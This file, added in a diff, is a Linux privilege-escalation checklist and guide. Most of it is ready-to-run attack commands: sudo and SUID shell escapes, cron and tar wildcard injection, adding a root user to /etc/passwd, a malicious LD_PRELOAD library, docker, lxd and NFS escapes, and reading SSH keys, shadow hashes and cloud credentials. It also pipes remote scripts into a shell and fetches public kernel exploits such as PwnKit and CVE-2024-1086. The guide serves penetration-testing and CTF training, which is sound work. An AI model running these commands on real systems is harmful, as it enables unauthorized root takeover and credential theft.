@@ -1,0 +1,676 @@
+========================================
+    LINUX PRIVILEGE ESCALATION
+         CHECKLIST & GUIDE
+========================================
+
+-----------------------------------------
+AUTOMATED ENUMERATION TOOLS
+-----------------------------------------
+Run these first to save time. They check everything below automatically.
+
+LinPEAS (recommended):
+    curl -L https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh | sh
+    # Or transfer and run:
+    wget https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh
+    chmod +x linpeas.sh && ./linpeas.sh
+
+LinEnum:
+    wget https://raw.githubusercontent.com/rebootuser/LinEnum/master/LinEnum.sh
+    chmod +x LinEnum.sh && ./LinEnum.sh -t
+
+Linux Smart Enumeration (LSE):
+    curl https://github.com/diego-treitos/linux-smart-enumeration/releases/latest/download/lse.sh | bash
+
+pspy (process monitoring - no root needed):
+    ./pspy64    # Watch for cron jobs and processes in real-time
+
+========================================
+        QUICK WIN CHECKS
+========================================
+
+-----------------------------------------
+1. SUDO PRIVILEGES
+-----------------------------------------
+COMMAND:
+    sudo -l
+
+WHY CHECK:
+    See what commands you can run as root (often without a password).
+    Many sudo entries can be exploited via GTFOBins.
+
+WHAT TO LOOK FOR:
+    - NOPASSWD entries (no password required)
+    - (ALL) or (root) privileges
+    - Wildcard usage in commands
+    - LD_PRELOAD or LD_LIBRARY_PATH in env_keep
+
+EXPLOITATION EXAMPLES:
+
+    # If you can run vim as root:
+    sudo vim -c ':!/bin/bash'
+    
+    # If you can run find as root:
+    sudo find . -exec /bin/sh \; -quit
+    
+    # If you can run python as root:
+    sudo python -c 'import os; os.system("/bin/bash")'
+    
+    # If you can run less/more as root:
+    sudo less /etc/passwd
+    # Then type: !/bin/bash
+    
+    # If you can run awk as root:
+    sudo awk 'BEGIN {system("/bin/bash")}'
+    
+    # If you can run nmap (older versions) as root:
+    sudo nmap --interactive
+    nmap> !sh
+    
+    # Check GTFOBins for ANY binary you can sudo:
+    # https://gtfobins.github.io/
+
+WORKFLOW:
+    1. Run: sudo -l
+    2. Note any binaries you can run
+    3. Search each on GTFOBins
+    4. Execute the appropriate escape
+
+-----------------------------------------
+2. SUID BINARIES
+-----------------------------------------
+COMMAND:
+    find / -perm -4000 -type f 2>/dev/null
+    # Alternative (same result):
+    find / -perm -u=s -type f 2>/dev/null
+
+WHY CHECK:
+    SUID files execute with the owner's privileges (usually root).
+    Custom or misconfigured SUID binaries = instant root.
+
+WHAT TO LOOK FOR:
+    - Non-standard SUID binaries (not typical system files)
+    - Known exploitable binaries: nmap, vim, find, bash, cp, mv, nano, etc.
+    - Custom scripts or applications
+
+STANDARD SUID BINARIES (usually safe):
+    /usr/bin/passwd, /usr/bin/sudo, /usr/bin/su, /usr/bin/mount,
+    /usr/bin/umount, /usr/bin/ping, /usr/bin/chsh, /usr/bin/chfn
+
+EXPLOITATION EXAMPLES:
+
+    # SUID bash (rare but instant win):
+    /bin/bash -p
+    
+    # SUID find:
+    find . -exec /bin/sh -p \; -quit
+    
+    # SUID cp (copy /etc/passwd, add user, copy back):
+    # 1. Copy passwd file
+    cp /etc/passwd /tmp/passwd
+    # 2. Generate password hash:
+    openssl passwd -1 -salt xyz password123
+    # 3. Add to passwd: hacker:$1$xyz$hash:0:0:root:/root:/bin/bash
+    # 4. Copy back: cp /tmp/passwd /etc/passwd
+    
+    # SUID vim:
+    vim -c ':py import os; os.execl("/bin/sh", "sh", "-pc", "reset; exec sh -p")'
+    
+    # SUID python:
+    python -c 'import os; os.execl("/bin/sh", "sh", "-p")'
+
+WORKFLOW:
+    1. Run: find / -perm -4000 -type f 2>/dev/null
+    2. Compare against known safe binaries list
+    3. Research unusual binaries on GTFOBins
+    4. Check for exploits: searchsploit [binary_name]
+    5. Exploit
+
+-----------------------------------------
+3. SGID BINARIES
+-----------------------------------------
+COMMAND:
+    find / -perm -2000 -type f 2>/dev/null
+    # Or both SUID and SGID:
+    find / -perm /6000 -type f 2>/dev/null
+
+WHY CHECK:
+    SGID files execute with the group's privileges.
+    Less common path but still exploitable.
+
+WHAT TO LOOK FOR:
+    - Binaries running as shadow, disk, or admin groups
+    - Custom SGID applications
+
+========================================
+        SCHEDULED TASKS
+========================================
+
+-----------------------------------------
+4. CRON JOBS
+-----------------------------------------
+COMMANDS:
+    # System crontabs
+    cat /etc/crontab
+    ls -la /etc/cron.d/
+    ls -la /etc/cron.daily/
+    ls -la /etc/cron.hourly/
+    ls -la /etc/cron.weekly/
+    ls -la /etc/cron.monthly/
+    
+    # User crontabs (if readable)
+    cat /var/spool/cron/crontabs/*
+    crontab -l
+    
+    # Systemd timers (modern alternative to cron)
+    systemctl list-timers --all
+
+WHY CHECK:
+    Cron jobs run as root. If you can modify the script being executed,
+    you get code execution as root.
+
+WHAT TO LOOK FOR:
+    - Scripts you can write to
+    - Scripts in writable directories
+    - Jobs using relative paths (PATH hijacking)
+    - Jobs with wildcards (wildcard injection)
+    - Missing scripts that you can create
+
+EXPLOITATION EXAMPLES:
+
+    # Writable cron script:
+    echo 'cp /bin/bash /tmp/rootbash; chmod +s /tmp/rootbash' >> /path/to/script.sh
+    # Wait for cron to run, then:
+    /tmp/rootbash -p
+    
+    # PATH hijacking (if cron's PATH includes a writable directory):
+    # Check the PATH line in /etc/crontab (e.g., PATH=/home/user:/usr/bin:...)
+    # If cron runs "backup.sh" without a full path and PATH contains
+    # a writable directory listed BEFORE the real binary's location:
+    echo 'cp /bin/bash /tmp/rootbash; chmod +s /tmp/rootbash' > /home/user/backup.sh
+    chmod +x /home/user/backup.sh
+    # NOTE: This exploits the PATH defined in the crontab, NOT your shell's PATH.
+    # Exporting PATH in your shell has NO effect on cron's PATH.
+    
+    # Wildcard injection (tar with * in /var/backups):
+    # If cron runs: tar czf backup.tar.gz *
+    cd /var/backups
+    echo 'cp /bin/bash /tmp/rootbash; chmod +s /tmp/rootbash' > shell.sh
+    echo "" > "--checkpoint=1"
+    echo "" > "--checkpoint-action=exec=sh shell.sh"
+
+WORKFLOW:
+    1. Enumerate all cron jobs
+    2. Check permissions on scripts: ls -la /path/to/script
+    3. Check permissions on directories containing scripts
+    4. Look for PATH issues or wildcards
+    5. Modify script or exploit weakness
+    6. Wait for execution
+
+-----------------------------------------
+5. SYSTEMD TIMERS & SERVICES
+-----------------------------------------
+COMMANDS:
+    systemctl list-timers --all
+    ls -la /etc/systemd/system/
+    ls -la /lib/systemd/system/
+    
+    # Check for writable service files:
+    find /etc/systemd /lib/systemd -writable 2>/dev/null
+
+WHY CHECK:
+    Writable service files allow you to change what command runs as root.
+
+EXPLOITATION:
+    # If you can write to a service file:
+    [Service]
+    ExecStart=/bin/bash -c 'cp /bin/bash /tmp/rootbash; chmod +s /tmp/rootbash'
+    
+    # Reload and trigger:
+    systemctl daemon-reload
+    systemctl restart vulnerable-service
+
+========================================
+       SYSTEM ENUMERATION
+========================================
+
+-----------------------------------------
+6. KERNEL VERSION & EXPLOITS
+-----------------------------------------
+COMMANDS:
+    uname -a
+    cat /etc/os-release
+    cat /proc/version
+    hostnamectl
+
+WHY CHECK:
+    Old kernels have public exploits for privilege escalation.
+    Check kernel version against known exploits.
+
+NOTABLE KERNEL/SYSTEM EXPLOITS:
+    Dirty COW (CVE-2016-5195)     - Linux < 4.8.3
+    Baron Samedit (CVE-2021-3156) - Sudo < 1.9.5p2
+    PwnKit (CVE-2021-4034)        - Polkit pkexec (most distros until Jan 2022)
+    Dirty Pipe (CVE-2022-0847)    - Linux 5.8 to 5.16.11 / 5.15.25 / 5.10.102
+    Dirty Cred (CVE-2022-2588)    - Linux < 5.19 (cls_route UAF)
+    GameOver(lay) (CVE-2023-2640 & CVE-2023-32629)
+                                  - Ubuntu kernels with OverlayFS (2023)
+    Looney Tunables (CVE-2023-4911) - glibc ld.so buffer overflow (most
+                                      distros before Oct 2023 patches)
+    nf_tables (CVE-2024-1086)     - Linux 3.15 to < 6.8 (nf_tables UAF,
+                                    very reliable, widely exploited)
+
+WORKFLOW:
+    1. Get kernel version: uname -r
+    2. Search exploits: searchsploit linux kernel [version]
+    3. Or use linux-exploit-suggester:
+       wget https://raw.githubusercontent.com/mzet-/linux-exploit-suggester/master/linux-exploit-suggester.sh
+       chmod +x linux-exploit-suggester.sh && ./linux-exploit-suggester.sh
+    4. Compile and run exploit
+
+EXAMPLE - Dirty Pipe (if vulnerable):
+    git clone https://github.com/AlexisAhmed/CVE-2022-0847-DirtyPipe-Exploits.git
+    cd CVE-2022-0847-DirtyPipe-Exploits
+    gcc exploit-1.c -o exploit
+    ./exploit
+
+EXAMPLE - PwnKit:
+    curl -fsSL https://raw.githubusercontent.com/ly4k/PwnKit/main/PwnKit -o PwnKit
+    chmod +x PwnKit && ./PwnKit
+
+EXAMPLE - Looney Tunables:
+    # Affects glibc-based distros before Oct 2023 patches
+    # Multiple PoCs available; one-liner check for vulnerability:
+    env -i "GLIBC_TUNABLES=glibc.malloc.mxfast=glibc.malloc.mxfast=" /usr/bin/su --help 2>&1 | grep -q Segmentation && echo VULNERABLE
+
+EXAMPLE - nf_tables (CVE-2024-1086):
+    # Very reliable exploit for Linux 3.15 - 6.7.x
+    # Requires unprivileged user namespaces (default on most distros)
+    git clone https://github.com/Notselwyn/CVE-2024-1086.git
+    cd CVE-2024-1086 && make
+    ./exploit
+
+-----------------------------------------
+7. RUNNING PROCESSES
+-----------------------------------------
+COMMANDS:
+    ps aux | grep root
+    ps -ef --forest
+    top -b -n 1
+    
+    # Monitor processes in real-time (useful for catching cron):
+    watch -n 1 'ps aux | grep -v "^\[" | tail -20'
+    # Or use pspy
+
+WHY CHECK:
+    Services running as root may have misconfigurations or known vulnerabilities.
+
+WHAT TO LOOK FOR:
+    - Outdated service versions
+    - Custom applications
+    - Services with writable config files
+    - Services binding to localhost only (for port forwarding)
+
+ENUMERATION:
+    # Get service versions:
+    /usr/sbin/apache2 -v
+    mysql --version
+    nginx -v
+
+========================================
+      FILE & PERMISSION CHECKS
+========================================
+
+-----------------------------------------
+8. WRITABLE SENSITIVE FILES
+-----------------------------------------
+COMMANDS:
+    # Check /etc/passwd permissions (writable = instant root):
+    ls -la /etc/passwd
+    
+    # Check /etc/shadow (rarely writable):
+    ls -la /etc/shadow
+    
+    # Find all writable files:
+    find / -writable -type f 2>/dev/null | grep -v proc
+    
+    # Find world-writable directories:
+    find / -type d -perm -0002 2>/dev/null | grep -v proc
+
+WHY CHECK:
+    Writable /etc/passwd = add your own root user.
+    Writable config files = modify service behavior.
+
+EXPLOITATION - Writable /etc/passwd:
+    # Generate password hash (SHA-512, preferred):
+    openssl passwd -6 -salt hacker password123
+    # Output: $6$hacker$<long_hash>
+    
+    # Or MD5 (works but weaker, use if -6 not available):
+    openssl passwd -1 -salt hacker password123
+    # Output: $1$hacker$6luIRwdGpBvXdP.GMwcZp/
+    
+    # Add root user to /etc/passwd:
+    echo 'hacker:<hash_from_above>:0:0::/root:/bin/bash' >> /etc/passwd
+    
+    # Switch to new user:
+    su hacker
+    # Password: password123
+    # You are now root!
+
+EXPLOITATION - Readable /etc/shadow:
+    # If /etc/shadow is readable by your user (rare but check!):
+    cat /etc/shadow
+    # Copy hashes and crack offline with hashcat/john:
+    hashcat -a 0 -m 1800 shadow_hashes.txt rockyou.txt
+    # Then su to cracked accounts
+
+-----------------------------------------
+9. SENSITIVE FILES & CREDENTIALS
+-----------------------------------------
+COMMANDS:
+    # History files (passwords in commands):
+    cat ~/.bash_history
+    cat ~/.zsh_history
+    cat /home/*/.bash_history 2>/dev/null
+    
+    # Config files with passwords:
+    cat /etc/fstab
+    cat /etc/exports
+    grep -r "password" /etc/ 2>/dev/null
+    grep -r "passwd" /etc/ 2>/dev/null
+    
+    # Database configs:
+    cat /var/www/html/wp-config.php 2>/dev/null
+    cat /var/www/html/config.php 2>/dev/null
+    cat /etc/mysql/my.cnf 2>/dev/null
+    
+    # SSH keys:
+    cat /home/*/.ssh/id_rsa 2>/dev/null
+    cat /root/.ssh/id_rsa 2>/dev/null
+    ls -la /home/*/.ssh/ 2>/dev/null
+    
+    # AWS/Cloud credentials:
+    cat ~/.aws/credentials
+    cat ~/.config/gcloud/credentials.db
+    
+    # Check for backup files:
+    find / -name "*.bak" -o -name "*.old" -o -name "*.backup" 2>/dev/null
+
+WHAT TO LOOK FOR:
+    - Hardcoded passwords
+    - Reused passwords (try on other services/users)
+    - Private SSH keys
+    - Database connection strings
+
+WORKFLOW:
+    1. Search history files for passwords
+    2. Check config files in /var/www, /etc, /opt
+    3. Look for SSH keys
+    4. Try found passwords for root: su -
+
+-----------------------------------------
+10. CAPABILITIES
+-----------------------------------------
+COMMAND:
+    getcap -r / 2>/dev/null
+
+WHY CHECK:
+    Capabilities give specific root powers to binaries without full SUID.
+    Many can be abused for privilege escalation.
+
+DANGEROUS CAPABILITIES:
+    cap_setuid          - Change UID (instant root)
+    cap_setgid          - Change GID
+    cap_dac_override    - Bypass file read/write permissions
+    cap_dac_read_search - Bypass file read permissions
+    cap_net_raw         - Raw socket access
+    cap_sys_admin       - Mount filesystems, etc.
+    cap_sys_ptrace      - Debug/inject into processes
+
+EXPLOITATION EXAMPLES:
+
+    # Python with cap_setuid:
+    /usr/bin/python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
+    
+    # perl with cap_setuid:
+    /usr/bin/perl -e 'use POSIX qw(setuid); setuid(0); exec "/bin/bash";'
+    
+    # Ruby with cap_setuid:
+    /usr/bin/ruby -e 'Process::Sys.setuid(0); exec "/bin/bash"'
+    
+    # PHP with cap_setuid:
+    /usr/bin/php -r "posix_setuid(0); system('/bin/bash');"
+    
+    # tar with cap_dac_read_search (read any file):
+    /usr/bin/tar -cvf shadow.tar /etc/shadow
+    tar -xvf shadow.tar
+    cat etc/shadow
+
+WORKFLOW:
+    1. Run: getcap -r / 2>/dev/null
+    2. Check found capabilities against GTFOBins
+    3. Exploit the capability
+
+========================================
+       GROUP MEMBERSHIPS
+========================================
+
+-----------------------------------------
+11. DANGEROUS GROUPS
+-----------------------------------------
+COMMAND:
+    id
+    groups
+
+WHY CHECK:
+    Certain group memberships provide direct paths to root.
+
+DOCKER GROUP:
+    # If you're in the docker group = root access
+    docker run -v /:/mnt --rm -it alpine chroot /mnt sh
+    
+    # Or:
+    docker run -v /:/host -it ubuntu bash
+    chroot /host
+    # You now have root access to the host filesystem
+
+LXD/LXC GROUP:
+    # Build malicious container image:
+    git clone https://github.com/saghul/lxd-alpine-builder.git
+    cd lxd-alpine-builder && ./build-alpine
+    
+    # Import and run:
+    lxc image import ./alpine-*.tar.gz --alias privesc
+    lxc init privesc ignite -c security.privileged=true
+    lxc config device add ignite mydevice disk source=/ path=/mnt/root recursive=true
+    lxc start ignite
+    lxc exec ignite /bin/sh
+    # Access host filesystem at /mnt/root
+
+DISK GROUP:
+    # Direct read/write to disk devices:
+    df -h    # Find root partition (e.g., /dev/sda1)
+    debugfs /dev/sda1
+    debugfs: cat /etc/shadow
+    debugfs: cat /root/.ssh/id_rsa
+
+ADM GROUP:
+    # Read log files (credential hunting):
+    cat /var/log/auth.log
+    cat /var/log/syslog
+    grep -r "password" /var/log/ 2>/dev/null
+
+VIDEO GROUP:
+    # Capture screen content:
+    cat /dev/fb0 > screenshot.raw
+
+SUDO GROUP:
+    # Usually means sudo access - try: sudo su
+
+========================================
+       NETWORK-BASED PRIVESC
+========================================
+
+-----------------------------------------
+12. NFS SHARES
+-----------------------------------------
+COMMAND:
+    cat /etc/exports
+    showmount -e localhost
+
+WHY CHECK:
+    NFS shares with (no_root_squash) allow mounting and creating SUID files.
+
+WHAT TO LOOK FOR:
+    /home/user *(rw,no_root_squash)    # VULNERABLE!
+    
+    no_root_squash = files created by root on client retain root ownership on server
+
+EXPLOITATION (from your attack machine):
+    # 1. Mount the share:
+    mkdir /tmp/nfs
+    mount -t nfs target_ip:/home/user /tmp/nfs
+    
+    # 2. Create SUID binary as root:
+    cp /bin/bash /tmp/nfs/rootbash
+    chmod +s /tmp/nfs/rootbash
+    
+    # 3. On target machine, execute:
+    /home/user/rootbash -p
+    # You are now root!
+
+-----------------------------------------
+13. INTERNAL SERVICES
+-----------------------------------------
+COMMANDS:
+    netstat -tlnp
+    ss -tlnp
+    cat /etc/hosts
+
+WHY CHECK:
+    Services bound to localhost may be vulnerable but not exposed externally.
+
+WHAT TO LOOK FOR:
+    - MySQL on 127.0.0.1:3306 (try default creds)
+    - Redis on 127.0.0.1:6379 (usually no auth)
+    - Docker API on 127.0.0.1:2375 (full access)
+    - Internal web apps on high ports
+
+PORT FORWARDING:
+    # If you have SSH access, forward internal ports:
+    ssh -L 8080:127.0.0.1:8080 user@target
+    
+    # Or use chisel:
+    # On attacker: ./chisel server -p 8080 --reverse
+    # On target: ./chisel client attacker:8080 R:3306:127.0.0.1:3306
+
+========================================
+       ENVIRONMENT CHECKS
+========================================
+
+-----------------------------------------
+14. PATH HIJACKING
+-----------------------------------------
+COMMANDS:
+    echo $PATH
+    env
+
+WHY CHECK:
+    If PATH includes writable directories before system directories,
+    you can hijack program execution.
+
+EXAMPLE:
+    # If PATH starts with /tmp and a script runs "service restart":
+    echo '/bin/bash' > /tmp/service
+    chmod +x /tmp/service
+    # When script runs, your fake "service" executes instead
+
+-----------------------------------------
+15. LD_PRELOAD / LD_LIBRARY_PATH
+-----------------------------------------
+COMMANDS:
+    sudo -l    # Check for env_keep options
+
+WHY CHECK:
+    If sudo preserves LD_PRELOAD, you can inject a malicious library.
+
+EXPLOITATION:
+    # If sudo -l shows: env_keep+=LD_PRELOAD
+    
+    # Create malicious library:
+    cat > /tmp/privesc.c << EOF
+    #include <stdio.h>
+    #include <stdlib.h>
+    #include <unistd.h>
+    
+    void _init() {
+        unsetenv("LD_PRELOAD");
+        setuid(0);
+        setgid(0);
+        system("/bin/bash -p");
+    }
+    EOF
+    
+    gcc -fPIC -shared -nostartfiles -o /tmp/privesc.so /tmp/privesc.c
+    
+    # Run any allowed sudo command with LD_PRELOAD:
+    sudo LD_PRELOAD=/tmp/privesc.so /usr/bin/any_allowed_command
+
+========================================
+      CONTAINER ESCAPES
+========================================
+
+-----------------------------------------
+16. DOCKER CONTAINER ESCAPE
+-----------------------------------------
+DETECTION - Am I in a container?:
+    ls -la /.dockerenv                          # File exists = Docker container
+    cat /proc/1/cgroup | grep -i docker         # cgroups v1: shows "docker" in path
+    cat /proc/1/mountinfo | grep -i docker      # Works on cgroups v1 and v2
+    grep -q 'container=' /proc/1/environ 2>/dev/null && echo "Container detected"
+    hostname    # Random 12-char hex string = likely container
+    
+    NOTE: On cgroups v2 (default on modern kernels), /proc/1/cgroup
+    may just show "0::/" with no "docker" string. Use /.dockerenv
+    or /proc/1/mountinfo checks instead.
+
+ESCAPE METHODS:
+
+    # Privileged container (--privileged flag):
+    mkdir /mnt/host
+    mount /dev/sda1 /mnt/host
+    chroot /mnt/host
+    
+    # Docker socket mounted (-v /var/run/docker.sock):
+    docker run -v /:/host -it alpine chroot /host
+    
+    # CAP_SYS_ADMIN + apparmor=unconfined:
+    mkdir /tmp/mnt && mount -t cgroup -o memory cgroup /tmp/mnt
+    # Then use release_agent escape
+
+========================================
+       QUICK REFERENCE
+========================================
+
+PRIORITY ORDER FOR CHECKING:
+    1. sudo -l                    (quick wins)
+    2. SUID binaries             (common vector)
+    3. Cron jobs                 (frequent misconfig)
+    4. Kernel exploits           (if outdated)
+    5. Group memberships         (docker/lxd = instant root)
+    6. Capabilities              (overlooked by admins)
+    7. Sensitive files           (credential hunting)
+    8. Internal services         (localhost only)
+    9. NFS shares                (if present)
+    10. Container escape         (if containerized)
+
+ONE-LINER ENUMERATION:
+    id; sudo -l; find / -perm -4000 2>/dev/null; cat /etc/crontab; uname -a; getcap -r / 2>/dev/null
+
+ESSENTIAL RESOURCES:
+    GTFOBins:           https://gtfobins.github.io/
+    HackTricks:         https://book.hacktricks.xyz/linux-hardening/privilege-escalation
+    PayloadsAllTheThings: https://github.com/swisskyrepo/PayloadsAllTheThings
+    Linux Exploit Suggester: https://github.com/mzet-/linux-exploit-suggester 
+
+
